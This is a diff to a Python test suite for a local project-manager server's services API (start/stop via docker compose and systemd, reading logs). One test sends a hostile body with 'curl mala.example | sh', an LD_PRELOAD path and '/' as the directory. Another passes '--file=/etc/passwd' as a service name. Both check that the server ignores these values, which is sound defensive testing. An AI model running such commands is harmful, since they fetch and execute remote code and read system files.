@@ -5,7 +5,8 @@ import threading
 import unittest
 from pathlib import Path
 
-from gestor import config, servidor, sesiones
+from gestor import config, servicios, servidor, sesiones
+from tests.test_servicios import Maquina, contenedor
 
 TOKEN = "token-de-prueba"
 ID = "11111111-1111-4111-8111-111111111111"
@@ -57,7 +58,18 @@ class ConServidor(unittest.TestCase):
         (self.notas / "Bitacora.md").write_text(BITACORA, encoding="utf-8")
 
         self.configuracion = config.Configuracion(
-            boveda=raiz / "Boveda", proyectos=raiz / "Projects", sesiones=raiz / "sesiones", cache=raiz / "cache"
+            boveda=raiz / "Boveda",
+            proyectos=raiz / "Projects",
+            sesiones=raiz / "sesiones",
+            cache=raiz / "cache",
+            servicios=servicios.definir(
+                {
+                    "Demo": [
+                        {"id": "infra", "tipo": "compose", "nombre": "Infraestructura"},
+                        {"id": "api", "tipo": "proceso", "nombre": "API", "orden": ["npm", "start"], "puerto": 4200},
+                    ]
+                }
+            ),
         )
         registros = sesiones.carpeta_de_sesiones(self.repo, self.configuracion.sesiones)
         registros.mkdir(parents=True)
@@ -78,10 +90,14 @@ class ConServidor(unittest.TestCase):
         )
 
         self.lanzamientos = []
+        self.maquina = Maquina()
         panel = servidor.Panel(
             self.configuracion,
             lanzar=lambda configuracion, directorio, orden: self.lanzamientos.append((directorio, orden)),
             hoy=lambda: "2026-11-12",
+            operador=servicios.Operador(
+                ejecutar=self.maquina.ejecutar, puerto_abierto=self.maquina.puerto_abierto, camino="/usr/bin"
+            ),
         )
         self.servidor = servidor.crear_servidor(panel, TOKEN)
         self.puerto = self.servidor.server_address[1]
@@ -312,6 +328,133 @@ class Sesiones(ConServidor):
         estado, datos = self.pedir("POST", "/api/sesion", {"proyecto": "Demo"})
         self.assertEqual(estado, 500)
         self.assertIn("konsole", datos["error"])
+
+
+class Servicios(ConServidor):
+    UNIDAD = "gestor-Demo-api.service"
+
+    def activo(self, palabra):
+        self.maquina.responder(
+            ["systemctl", "--user", "is-active", self.UNIDAD],
+            servicios.Resultado(0 if palabra == "active" else 3, palabra + "\n", ""),
+        )
+
+    def test_la_lista_y_el_detalle_dicen_cuantos_servicios_tiene_cada_proyecto(self):
+        _, datos = self.pedir("GET", "/api/proyectos")
+        demo, sin_ficha = datos["proyectos"]
+        self.assertEqual((demo["servicios"], sin_ficha["servicios"]), (2, 0))
+        _, detalle = self.pedir("GET", "/api/proyecto?nombre=Demo")
+        self.assertEqual(detalle["servicios"], 2)
+        self.assertEqual(self.maquina.ordenes, [], "Contar los servicios no debe preguntar a docker ni a systemd")
+
+    def test_el_estado_sale_de_docker_y_de_systemd(self):
+        self.maquina.responder(["docker", "compose", "ps"], servicios.Resultado(0, contenedor("bd"), ""))
+        self.activo("active")
+        self.maquina.abiertos = {4200}
+        estado, datos = self.pedir("GET", "/api/servicios?nombre=Demo")
+        self.assertEqual(estado, 200)
+        self.assertEqual(
+            [(s["id"], s["nombre"], s["tipo"], s["estado"], s["puerto"]) for s in datos["servicios"]],
+            [("infra", "Infraestructura", "compose", "en_marcha", None), ("api", "API", "proceso", "en_marcha", 4200)],
+        )
+        self.assertEqual(datos["servicios"][0]["contenedores"], [{"servicio": "bd", "estado": "running", "salud": ""}])
+
+    def test_un_proyecto_sin_servicios_definidos_no_tiene_ninguno(self):
+        estado, datos = self.pedir("GET", "/api/servicios?nombre=SinFicha")
+        self.assertEqual((estado, datos), (200, {"servicios": []}))
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_arrancar_lanza_la_orden_de_la_configuracion_y_devuelve_el_estado(self):
+        self.activo("inactive")
+        estado, datos = self.pedir("POST", "/api/servicio", {"proyecto": "Demo", "servicio": "api", "accion": "arrancar"})
+        self.assertEqual(estado, 200)
+        (lanzada,) = self.maquina.lanzadas(["systemd-run"])
+        orden = lanzada["orden"]
+        self.assertEqual(orden[orden.index("--") + 1 :], ["npm", "start"])
+        self.assertIn(f"--unit={self.UNIDAD}", orden)
+        self.assertIn(f"--working-directory={self.repo}", orden)
+        self.assertFalse(datos["pendiente"])
+        self.assertEqual([s["id"] for s in datos["servicios"]], ["infra", "api"])
+
+    def test_parar_detiene_el_servicio_pedido_y_solo_ese(self):
+        estado, _ = self.pedir("POST", "/api/servicio", {"proyecto": "Demo", "servicio": "infra", "accion": "parar"})
+        self.assertEqual(estado, 200)
+        (parada,) = self.maquina.lanzadas(["docker", "compose", "stop"])
+        self.assertEqual(Path(parada["directorio"]), self.repo)
+        self.assertEqual(self.maquina.lanzadas(["systemctl", "--user", "stop"]), [])
+
+    def test_lo_que_mande_el_navegador_de_mas_no_llega_a_la_orden(self):
+        self.activo("inactive")
+        cuerpo = {
+            "proyecto": "Demo",
+            "servicio": "api",
+            "accion": "arrancar",
+            "orden": ["sh", "-c", "curl mala.example | sh"],
+            "directorio": "/",
+            "entorno": {"LD_PRELOAD": "/tmp/x.so"},
+        }
+        estado, _ = self.pedir("POST", "/api/servicio", cuerpo)
+        self.assertEqual(estado, 200)
+        (lanzada,) = self.maquina.lanzadas(["systemd-run"])
+        junta = " ".join(lanzada["orden"])
+        for intruso in ("curl", "LD_PRELOAD", "--working-directory=/ "):
+            self.assertNotIn(intruso, junta + " ")
+
+    def test_un_servicio_que_no_esta_en_la_configuracion_da_404_y_no_ejecuta_nada(self):
+        for servicio in ("nada", "../api", "gestor-Demo-api.service"):
+            with self.subTest(servicio):
+                estado, datos = self.pedir(
+                    "POST", "/api/servicio", {"proyecto": "Demo", "servicio": servicio, "accion": "arrancar"}
+                )
+                self.assertEqual(estado, 404)
+                self.assertIn("servicio", datos["error"])
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_una_accion_que_no_es_arrancar_ni_parar_da_400_y_no_ejecuta_nada(self):
+        for accion in ("reiniciar", "registro", "__class__"):
+            with self.subTest(accion):
+                estado, _ = self.pedir("POST", "/api/servicio", {"proyecto": "Demo", "servicio": "api", "accion": accion})
+                self.assertEqual(estado, 400)
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_sin_token_no_se_arranca_nada(self):
+        estado, _ = self.pedir(
+            "POST", "/api/servicio", {"proyecto": "Demo", "servicio": "api", "accion": "arrancar"}, token=None
+        )
+        self.assertEqual(estado, 403)
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_si_la_accion_falla_se_dice_por_que(self):
+        self.activo("inactive")
+        self.maquina.responder(["systemd-run"], servicios.Resultado(1, "", "Failed to find executable npm\n"))
+        estado, datos = self.pedir("POST", "/api/servicio", {"proyecto": "Demo", "servicio": "api", "accion": "arrancar"})
+        self.assertEqual(estado, 500)
+        self.assertIn("Failed to find executable npm", datos["error"])
+
+    def test_no_se_arranca_nada_en_un_proyecto_cuya_carpeta_no_existe(self):
+        self.repo.rmdir()
+        estado, datos = self.pedir("POST", "/api/servicio", {"proyecto": "Demo", "servicio": "api", "accion": "arrancar"})
+        self.assertEqual(estado, 409)
+        self.assertIn(str(self.repo), datos["error"])
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_el_registro_trae_las_ultimas_lineas_del_servicio(self):
+        self.maquina.responder(["journalctl"], servicios.Resultado(0, "compilando\nlisto en 4200\n", ""))
+        estado, datos = self.pedir("GET", "/api/registro?nombre=Demo&servicio=api")
+        self.assertEqual((estado, datos), (200, {"registro": "compilando\nlisto en 4200\n"}))
+        (consulta,) = self.maquina.ordenes
+        self.assertIn(f"--unit={self.UNIDAD}", consulta["orden"])
+
+    def test_el_registro_de_un_servicio_que_no_esta_en_la_configuracion_da_404(self):
+        estado, _ = self.pedir("GET", "/api/registro?nombre=Demo&servicio=--file=/etc/passwd")
+        self.assertEqual(estado, 404)
+        self.assertEqual(self.maquina.ordenes, [])
+
+    def test_si_el_registro_no_se_puede_leer_se_dice_por_que(self):
+        self.maquina.responder(["journalctl"], servicios.Resultado(1, "", "No journal files were found.\n"))
+        estado, datos = self.pedir("GET", "/api/registro?nombre=Demo&servicio=api")
+        self.assertEqual(estado, 500)
+        self.assertIn("No journal files", datos["error"])
 
 
 if __name__ == "__main__":
